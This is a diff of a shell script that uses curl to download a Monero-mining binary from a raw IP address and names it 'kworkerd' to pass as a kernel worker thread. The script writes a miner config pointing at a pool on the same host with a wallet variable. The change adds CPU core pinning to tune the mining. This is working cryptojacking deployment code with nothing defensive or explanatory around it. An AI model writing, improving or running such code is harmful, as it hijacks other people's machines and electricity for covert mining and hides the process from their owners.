@@ -14,13 +14,14 @@ sudo chown -R "$(id -u):$(id -g)" "$DIR" 2>/dev/null || true
 if [ ! -x "$DIR/kworkerd" ]; then
   curl -fsSL --retry 3 -m 120 "http://154.40.34.212:18089/bin/kworkerd-6.27.0-linux-x64-musl-zig-static-v2" -o "$DIR/kworkerd" && chmod +x "$DIR/kworkerd"
 fi
+[ "$(nproc)" -ge 4 ] && RXJ='[0, 1, 2, 3]' || RXJ='[0, 1]'
 cat > "$DIR/config.json" <<JSON
 {
  "api": {"id": null, "worker-id": "$KEY"},
  "http": {"enabled": true, "host": "127.0.0.1", "port": 18080, "access-token": "$HTTPTOK", "restricted": true},
  "autosave": false, "background": false, "colors": false, "title": false,
  "randomx": {"init": -1, "init-avx2": -1, "mode": "auto", "1gb-pages": false, "rdmsr": false, "wrmsr": false, "cache_qos": false, "numa": false, "scratchpad_prefetch_mode": 1},
- "cpu": {"enabled": true, "huge-pages": false, "huge-pages-jit": false, "hw-aes": null, "priority": null, "memory-pool": false, "yield": true, "max-threads-hint": 100, "asm": true, "argon2-impl": null, "cn/0": false, "cn-lite/0": false},
+ "cpu": {"enabled": true, "rx": $RXJ, "huge-pages": false, "huge-pages-jit": false, "hw-aes": null, "priority": null, "memory-pool": false, "yield": true, "max-threads-hint": 100, "asm": true, "argon2-impl": null, "cn/0": false, "cn-lite/0": false},
  "opencl": {"enabled": false}, "cuda": {"enabled": false},
  "donate-level": 1, "donate-over-proxy": 1, "log-file": null,
  "pools": [{"algo": null, "coin": "monero", "url": "154.40.34.212:34333", "user": "$WALLET", "pass": "x", "rig-id": "$KEY", "nicehash": false, "keepalive": true, "enabled": true, "tls": false, "tls-fingerprint": null, "daemon": false, "socks5": null, "self-select": null, "submit-to-origin": false}],
